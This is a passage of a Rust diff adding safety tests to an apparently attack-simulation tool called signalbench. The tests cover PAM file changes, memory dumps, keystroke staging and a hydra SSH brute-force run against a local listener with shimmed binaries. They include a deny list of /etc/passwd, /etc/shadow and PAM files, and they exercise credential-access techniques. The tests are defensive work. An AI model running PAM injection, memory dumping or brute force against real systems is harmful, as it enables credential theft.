+        assert!(!store.exists());
+        // the restore cannot happen: the directory is not writable
+        prepare();
+        fs::set_permissions(&etc, fs::Permissions::from_mode(0o555)).unwrap();
+        let e = if unsafe { libc::geteuid() } == 0 { None } else { Some(pam_cleanup(&artifacts).unwrap_err()) };
+        fs::set_permissions(&etc, fs::Permissions::from_mode(0o755)).unwrap();
+        if let Some(e) = e {
+            assert!(e.contains("not restored from") && e.contains("are kept"), "{e}");
+            assert!(backup.exists() && record.exists() && module.exists());
+        }
+        // no record to read: said, and nothing removed
+        fs::write(&record, "{").unwrap();
+        assert!(pam_cleanup(&artifacts).unwrap_err().contains("cannot read"));
+        assert!(backup.exists());
+    }
+
+    /// v1.10 rc 2, TG-2: without its record a changed PAM file is one no
+    /// cleanup knows of, so the record comes first or nothing changes.
+    #[test]
+    fn a_pam_change_that_cannot_be_recorded_is_not_made() {
+        let d = tempfile::tempdir().unwrap();
+        let at = |n: &str| d.path().join(n);
+        let (sshd, backup, record) = (at("sshd"), at("backup.bak"), at("record.json"));
+        fs::write(&sshd, SSHD).unwrap();
+        crate::safety::copy_backup_preserving_times(&sshd, &backup).unwrap();
+        let line = pam_line("/nonexistent/signalbench_pam_s.so", "s");
+        let changed = serde_json::json!({"pam_modified": true});
+        let add = |run: &mut RunFiles| {
+            add_recorded_pam_line(run, record.to_str().unwrap(), &changed, &sshd, &backup, &line)
+        };
+        fs::write(&record, "somebody else's").unwrap();
+        let mut run = RunFiles::new();
+        let e = add(&mut run).unwrap_err();
+        assert!(e.contains("already there"), "{e}");
+        assert_eq!(fs::read_to_string(&sshd).unwrap(), SSHD, "changed without a record");
+        assert_eq!(fs::read_to_string(&record).unwrap(), "somebody else's");
+        // and with one it is made
+        fs::remove_file(&record).unwrap();
+        add(&mut run).unwrap();
+        assert_eq!(fs::read_to_string(&sshd).unwrap(), format!("{SSHD}{line}"));
+        assert_eq!(fs::read_to_string(&record).unwrap(), changed.to_string());
+    }
+
+    /// `pam_file` comes from a config or Voltron --params: only an
+    /// unprotected plain file, and never through a link.
+    #[test]
+    fn only_a_plain_unprotected_pam_file_is_changed() {
+        for bad in ["/etc/pam.d/sudo", "/etc/pam.d/common-auth", "/etc/passwd", "/etc/shadow"] {
+            assert!(pam_target(bad).is_err(), "{bad}");
+        }
+        let d = tempfile::tempdir().unwrap();
+        let f = d.path().join("f");
+        fs::write(&f, "x").unwrap();
+        pam_target(f.to_str().unwrap()).unwrap();
+        let link = d.path().join("l");
+        std::os::unix::fs::symlink(&f, &link).unwrap();
+        assert!(pam_target(link.to_str().unwrap()).is_err());
+        // one an earlier run did not put back is not made worse
+        fs::write(&f, pam_line("/tmp/x.so", "old")).unwrap();
+        assert!(pam_target(f.to_str().unwrap()).unwrap_err().contains("earlier run"));
+        // the module the line names is never under a directory a reboot
+        // empties or another user can write to
+        assert!(PAM_STORE.starts_with("/var/lib/"));
+    }
+
+    /// rc safety S20: with gcore, a dump_file of /etc/passwd was renamed
+    /// over.  Whatever makes the dump, an existing or protected file is
+    /// refused before anything is attached to.
+    #[tokio::test]
+    async fn a_memory_dump_never_replaces_a_file() {
+        let d = tempfile::tempdir().unwrap();
+        let precious = d.path().join("precious");
+        fs::write(&precious, "keep").unwrap();
+        for target in ["/etc/passwd", precious.to_str().unwrap()] {
+            let mut c = TechniqueConfig::default();
+            c.parameters.insert("dump_file".into(), target.into());
+            let e = MemoryDumping {}.execute(&c, false).await.unwrap_err();
+            assert!(e.contains("refused"), "{target}: {e}");
+        }
+        assert_eq!(fs::read_to_string(&precious).unwrap(), "keep");
+    }
+
+    /// rc safety S8: the staged regions, the strace log and the raw keys were
+    /// 0644 in /tmp; they are in directories nobody else can enter now.
+    #[test]
+    fn memory_and_keystrokes_are_staged_out_of_reach() {
+        let source = include_str!("credential_access.rs");
+        for shared in ["signalbench_mem_region_", "signalbench_strace_attach.log", "signalbench_keylog_event", "signalbench_passwords_"] {
+            assert!(!source.contains(&format!("/tmp/{shared}")), "{shared} at a fixed path in /tmp");
+        }
+        assert!(!source.contains(concat!("File::", "create(")), "a file created with the umask's mode");
+    }
+
+    const BRUTE_FORCE_DIR: &str = "SIGNALBENCH_BRUTE_FORCE_TEST_DIR";
+
+    /// The child of the test below: PATH and the current directory are the
+    /// process's own.
+    #[tokio::test]
+    #[ignore = "started by the test below in a child process"]
+    async fn brute_force_child() {
+        let Ok(dir) = std::env::var(BRUTE_FORCE_DIR) else {
+            return;
+        };
+        let server = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let mut c = TechniqueConfig::default();
+        c.parameters.insert("target_host".into(), "127.0.0.1".into());
+        c.parameters.insert("target_port".into(), server.local_addr().unwrap().port().to_string());
+        let r = SSHBruteForce {}.execute(&c, false).await.unwrap();
+        let session = r.artifacts.iter().map(|a| Path::new(a).join("hydra.restore")).find(|f| f.exists());
+        println!("{}", r.message);
+        SSHBruteForce {}.cleanup(&r.artifacts).await.unwrap();
+        assert!(session.is_some_and(|f| !f.exists()), "hydra runs in the run's directory: {:?}", r.artifacts);
+        assert_eq!(fs::read_to_string(Path::new(&dir).join("passwd")).unwrap(), "root:x\n");
+    }
+
+    /// hydra ran in the directory signalbench was started from: root wrote
+    /// its session through a hydra.restore another user had linked to
+    /// /etc/passwd.  And an attempt counts as a success when the password
+    /// logged in -- not root's key -- with sshpass or without.
+    #[test]
+    fn hydra_runs_in_the_runs_directory_and_only_a_password_is_a_success() {
+        use std::os::unix::fs::{symlink, PermissionsExt};
+        if unsafe { libc::geteuid() } == 0 {
+            return; // as root it would make the test account
+        }
+        let d = tempfile::tempdir().unwrap();
+        let (bin, cwd) = (d.path().join("bin"), d.path().join("cwd"));
+        fs::create_dir(&bin).unwrap();
+        fs::create_dir(&cwd).unwrap();
+        fs::write(d.path().join("passwd"), "root:x\n").unwrap();
+        symlink(d.path().join("passwd"), cwd.join("hydra.restore")).unwrap();
+        for shell in ["sh", "bash"] {
+            symlink(format!("/bin/{shell}"), bin.join(shell)).unwrap();
+        }
+        let shim = |name: &str, body: &str| {
+            fs::write(bin.join(name), format!("#!/bin/sh\n{body}\n")).unwrap();
+            fs::set_permissions(bin.join(name), fs::Permissions::from_mode(0o755)).unwrap();
+        };
+        shim("hydra", "echo session > ./hydra.restore");
+        // root's key logs in unless ssh is told not to use it; the password
+        // "admin" (the third) works
+        shim(
+            "ssh",
+            "case \"$*\" in *PubkeyAuthentication=no*) ;; *) echo test; exit 0 ;; esac\n\
+             [ \"$SIGNALBENCH_ASKPASS_PASSWORD\" = admin ] && exit 0\n\
+             echo 'Permission denied (password).' >&2; exit 255",
+        );
+        for sshpass in [false, true] {
+            if sshpass {
+                shim("sshpass", "SIGNALBENCH_ASKPASS_PASSWORD=$2; export SIGNALBENCH_ASKPASS_PASSWORD; shift 2; exec \"$@\"");
+            }
+            let out = crate::utils::subprocess::StdCommand::new(std::env::current_exe().unwrap())
+                .args(["--exact", "techniques::credential_access::val110_tests::brute_force_child", "--ignored", "--nocapture"])
+                .env(BRUTE_FORCE_DIR, d.path())
+                .env("PATH", &bin)
+                .current_dir(&cwd)
+                .output()
+                .unwrap();
+            let said = String::from_utf8_lossy(&out.stdout);
+            assert!(out.status.success(), "{said}\n{}", String::from_utf8_lossy(&out.stderr));
+            assert!(said.contains("8 attempts (7 failed, 1 successful) - 7 reached"), "sshpass {sshpass}: {said}");
+        }
+    }
+
+    /// Without strace's limit T1003.001 waited for PID 1 to exit (rc safety
+    /// S16).
+    #[tokio::test]
+    async fn an_attach_that_never_ends_is_stopped() {
+        let d = tempfile::tempdir().unwrap();
+        let started = std::time::Instant::now();
+        let said = strace_attach(&["sleep".into(), "600".into()], d.path().join("log").to_str().unwrap()).await;
+        assert!(started.elapsed() < Duration::from_secs(10), "{:?}", started.elapsed());
+        assert!(said.contains("stopped"), "{said}");
     }
 }
